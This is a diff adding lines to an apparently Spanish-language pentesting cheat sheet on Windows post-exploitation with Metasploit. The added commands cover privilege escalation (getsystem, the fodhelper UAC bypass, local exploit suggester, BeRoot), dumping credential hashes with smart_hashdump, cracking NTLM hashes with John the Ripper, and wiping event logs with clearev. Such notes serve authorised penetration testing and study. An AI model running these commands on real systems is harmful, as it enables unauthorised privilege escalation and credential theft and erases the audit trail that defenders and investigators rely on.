@@ -550,6 +550,29 @@ https://book.hacktricks.xyz/generic-methodologies-and-resources/shells/msfvenom
 
 https://www.hackingarticles.in/metasploit-for-pentester-migrate/
 
-use post/multi/recon/local_exploit_suggester
+`getsystem -t 1`
+
+`use exploit/windows/local/bypassuac_fodhelper`
+
+`use post/multi/recon/local_exploit_suggester`
+
+`BeRoot.exe`
+
+
+**Dump hashes**
+
+`post/windows/gather/smart_hashdump`
+
+
+**CRACKING HASHES**
+
+john --format=NT --wordlist=wordlist.txt  hash_ntlm.txt
+
+
+**Limpiar huellas**
+
+`clearev`
+
+
 
 
